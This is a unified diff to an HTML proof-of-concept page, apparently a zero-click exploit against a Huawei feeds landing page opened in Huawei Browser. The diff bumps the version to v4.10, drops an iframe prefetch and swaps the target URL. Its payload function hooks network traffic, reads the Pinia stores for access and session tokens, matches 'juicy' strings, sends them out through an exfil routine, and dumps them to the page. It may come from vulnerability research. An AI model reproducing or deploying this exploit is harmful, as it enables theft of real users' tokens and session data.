@@ -5,7 +5,7 @@
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>加载中…</title>
 <link rel="preconnect" href="https://feeds-drcn.cloud.huawei.com.cn">
-<link rel="prefetch" href="https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10510741022426">
+
 <style>
 body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14px}
 #ver{position:fixed;top:8px;left:8px;background:#333;color:#0f0;padding:4px 10px;border-radius:4px;font-size:13px;font-family:monospace;font-weight:bold}
@@ -13,10 +13,10 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v4.9 单页零click</div>
+<div id="ver">POC v4.10 单页零click</div>
 <div id="st">初始化…</div>
-<!-- 隐藏iframe预热：victim响应预取+renderer孵化（原始100%形态核心） -->
-<iframe src="https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10510741022426&to_app=hwbrowser&dy_scenario=topicinside&tn=b4c9d0f693f3ba63af5db762e9a4ca88972e7d76d1f1db230d8df3dffdbe2d67&channel=-1&ctype=news&cpid=666&r=CN&pageType=26&share_to=system" style="width:1px;height:1px;opacity:0.05"></iframe>
+<!-- v4.10：不预取victim响应（iframe预热会以匿名上下文缓存SSR响应，
+导致主导航复用无登录态版本=hasLoggedOn=0+工具栏消失）；仅preconnect暖连接 -->
 <p style="font-size:12px;color:#999">（若下方显示窗不足或自动触发失败，降级为手动单击下方链接）</p>
 <a id="go" href="#" style="font-size:22px">降级用：手动单击我</a>
 
@@ -32,13 +32,13 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
  *   $pinia._s直接读取全部store state=AT/ST的JS侧落地。
  * ===================================================================== */
 
-var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10510741022426&to_app=hwbrowser&dy_scenario=topicinside&tn=b4c9d0f693f3ba63af5db762e9a4ca88972e7d76d1f1db230d8df3dffdbe2d67&channel=-1&ctype=news&cpid=666&r=CN&pageType=26&share_to=system';
+var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10510741038946&to_app=hwbrowser&dy_scenario=topicinside&tn=1faa43ce70742fa8bdcc8f61f48501caa474cfdbbd8a21b5ba52784f96a20d3f&channel=-1&ctype=news&cpid=666&r=CN&pageType=26&share_to=link';
 
 /* 胜出分支：huawei域落地→环境枚举+invoke+origin数据+网络钩子+store遍历 */
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v4.9' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v4.10' + ' ' + location.href };
   try {
     var prev = localStorage.getItem('p3r');
     if (prev) { R.prev = prev.substring(0, 150); }
@@ -78,7 +78,7 @@ function WIN_PAYLOAD() {
       if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
         window.__P3_X = 1;
         exfil('x_' + id, line);
-        try { alert('[H-016 P3-EXFIL v4.9] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.10] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
       } else {
         R['spy_' + id] = line;
       }
@@ -104,7 +104,7 @@ function WIN_PAYLOAD() {
       var s = String(line || '');
       if (s.length > 40 && JUICY.test(s)) {
         exfil('x_' + tag, s);
-        try { alert('[H-016 P3-EXFIL v4.9] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.10] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
       } else {
         R[tag] = s.substring(0, 500);
       }
@@ -225,7 +225,7 @@ function WIN_PAYLOAD() {
       document.write('<!DOCTYPE html><html><head><meta charset="utf-8"><title>P3-DUMP</title>' +
         '<style>body{background:#111;color:#0f0;font:12px/1.6 monospace;padding:10px;word-break:break-all;white-space:pre-wrap}' +
         '#h{color:#ff0;font-weight:bold;font-size:14px;margin-bottom:8px}</style></head><body>' +
-        '<div id="h">[H-016 P3-DUMP v4.9] ' + location.href + '</div>' + safe + '</body></html>');
+        '<div id="h">[H-016 P3-DUMP v4.10] ' + location.href + '</div>' + safe + '</body></html>');
       document.close();
     } catch (e) { }
   }
